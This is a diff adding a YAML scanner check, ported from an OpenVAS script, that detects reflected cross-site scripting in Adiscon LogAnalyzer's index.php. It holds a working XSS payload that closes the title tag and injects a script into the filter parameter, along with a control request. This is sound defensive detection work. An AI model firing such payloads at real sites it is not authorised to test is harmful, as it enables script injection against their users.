@@ -1,0 +1,110 @@
+# Adiscon LogAnalyzer — reflected cross-site scripting in index.php (filter parameter)
+#
+# index.php of Adiscon LogAnalyzer before 3.4.3 writes the filter parameter into the page title without
+# escaping it.
+#
+# Detection (QoD 70, read-only): under /loganalyzer, /log, /syslog and the web root, the index page must
+# answer 200 with a LogAnalyzer page; then GET index.php?filter=</title><script>alert('noctis<random>')</script>
+# must reflect the script tag unescaped, while the same request to a random page of the same directory must
+# not reflect it (a server that echoes any URL is not reported).
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_loganalyzer_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: the payload carries a random marker, the install directory is probed and a
+# control request rules out echo servers.
+uid: 84d9c6e9-f8c5-4fc8-9516-1bdeb1bd362f
+name: "Adiscon LogAnalyzer index.php filter reflected cross-site scripting"
+description: |
+  The index.php script of Adiscon LogAnalyzer before 3.4.3 reflects its filter parameter into the page
+  without escaping it, which allows cross-site scripting.
+
+  This check looks for a LogAnalyzer page (HTTP 200) under /loganalyzer, /log, /syslog and the web root, then
+  requests index.php with a filter value that closes the title and adds a script tag carrying a random marker.
+  The issue is reported when the reply returns that script tag unescaped and a control request to a random
+  page of the same directory does not return it. Nothing is written to the target.
+cves: []
+severity: high
+category: xss
+confidence_base: 0.30
+tags: [loganalyzer, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_loganalyzer_mult_vuln.nasl (GPL-2.0-only)
+  - "https://loganalyzer.adiscon.com/"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ tag: "</title><script>alert('" + m + "')</script>", ctl: "/" + m + ".php" }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["/loganalyzer", "/log", "/syslog", ""]
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    path: "{{base}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{base}}{{sc.ctl}}?filter={{sc.tag}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "page.status == 200 && type_of(page.body) == \"string\" && stridx(page.body, \"LogAnalyzer\") >= 0"
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{base}}/index.php?filter={{sc.tag}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "page.status == 200 && type_of(page.body) == \"string\" && stridx(page.body, \"LogAnalyzer\") >= 0"
+    store_as: resp
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: page.status == 200 && type_of(page.body) == "string" && stridx(page.body, "LogAnalyzer") >= 0 && resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && !(type_of(ctl.body) == "string" && stridx(ctl.body, sc.tag) >= 0) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Adiscon LogAnalyzer index.php reflected cross-site scripting"
+        description: "A request to index.php with a script tag in the filter parameter returned the tag unescaped: Adiscon LogAnalyzer reflects the parameter and is open to cross-site scripting."
+        remediation: "Upgrade Adiscon LogAnalyzer to 3.4.3 or later, or remove it from untrusted networks."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{base}}/index.php?filter=</title><script>alert('marker')</script> reflected the script tag unescaped"
+      stop: true
